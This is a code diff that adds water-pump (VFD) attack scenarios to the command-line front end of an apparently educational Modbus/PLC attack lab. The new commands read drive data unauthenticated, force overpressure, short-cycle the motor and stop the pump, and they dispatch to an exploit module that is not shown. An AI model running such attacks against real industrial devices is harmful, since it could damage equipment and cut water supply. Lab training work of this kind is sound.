@@ -35,6 +35,14 @@ MVHR ventilation (defaults to the MVHR port):
     python -m pwn_modbus.attacker mvhr-frost-off  # disable exchanger frost protection
     python -m pwn_modbus.attacker mvhr-restore    # reset to safe defaults
 
+VFD water pump (defaults to the VFD port):
+
+    python -m pwn_modbus.attacker vfd-dump         # read the drive (no auth)
+    python -m pwn_modbus.attacker vfd-overpressure # force max frequency -> dead-head the pump
+    python -m pwn_modbus.attacker vfd-shortcycle   # zero the min run time -> short-cycle
+    python -m pwn_modbus.attacker vfd-stop         # stop the pump (cut the water)
+    python -m pwn_modbus.attacker vfd-restore      # reset to safe defaults
+
 All scenarios target the local, simulated PLCs in this lab. Using them against any
 system you do not own and have permission to test is illegal.
 """
@@ -45,7 +53,7 @@ import argparse
 import asyncio
 
 from .. import config
-from . import exploits, hp_exploits, meter_exploits, mvhr_exploits, recon
+from . import exploits, hp_exploits, meter_exploits, mvhr_exploits, recon, vfd_exploits
 
 _HP_SCENARIOS = {
     "hp-dump",
@@ -69,6 +77,13 @@ _MVHR_SCENARIOS = {
     "mvhr-overspeed",
     "mvhr-frost-off",
     "mvhr-restore",
+}
+_VFD_SCENARIOS = {
+    "vfd-dump",
+    "vfd-overpressure",
+    "vfd-shortcycle",
+    "vfd-stop",
+    "vfd-restore",
 }
 
 
@@ -138,6 +153,15 @@ def main() -> None:
     p_os.add_argument("--level", type=int, default=200, help="fan level %% (default: %(default)s)")
     sub.add_parser("mvhr-frost-off", help="disable the exchanger's frost protection")
     sub.add_parser("mvhr-restore", help="reset the MVHR unit to safe defaults")
+    # VFD water pump.
+    sub.add_parser("vfd-dump", help="read all VFD telemetry and controls")
+    p_op = sub.add_parser("vfd-overpressure", help="force max frequency to dead-head the pump")
+    p_op.add_argument(
+        "--freq", type=float, default=70.0, help="forced frequency Hz (default: %(default)s)"
+    )
+    sub.add_parser("vfd-shortcycle", help="zero the minimum run time so the motor short-cycles")
+    sub.add_parser("vfd-stop", help="stop the pump (cut the water supply)")
+    sub.add_parser("vfd-restore", help="reset the VFD drive to safe defaults")
 
     args = parser.parse_args()
 
@@ -147,6 +171,8 @@ def main() -> None:
         defaults = (config.METER_HOST, config.METER_PORT, config.METER_UNIT_ID)
     elif args.scenario in _MVHR_SCENARIOS:
         defaults = (config.MVHR_HOST, config.MVHR_PORT, config.MVHR_UNIT_ID)
+    elif args.scenario in _VFD_SCENARIOS:
+        defaults = (config.VFD_HOST, config.VFD_PORT, config.VFD_UNIT_ID)
     else:
         defaults = (config.PLC_HOST, config.PLC_PORT, config.PLC_UNIT_ID)
     host = args.host if args.host is not None else defaults[0]
@@ -180,6 +206,11 @@ def main() -> None:
         "mvhr-overspeed": lambda: mvhr_exploits.overspeed(host, port, unit, args.level),
         "mvhr-frost-off": lambda: mvhr_exploits.frost_off(host, port, unit),
         "mvhr-restore": lambda: mvhr_exploits.restore(host, port, unit),
+        "vfd-dump": lambda: vfd_exploits.dump(host, port, unit),
+        "vfd-overpressure": lambda: vfd_exploits.overpressure(host, port, unit, args.freq),
+        "vfd-shortcycle": lambda: vfd_exploits.shortcycle(host, port, unit),
+        "vfd-stop": lambda: vfd_exploits.stop(host, port, unit),
+        "vfd-restore": lambda: vfd_exploits.restore(host, port, unit),
     }[args.scenario]
     asyncio.run(coro())
 
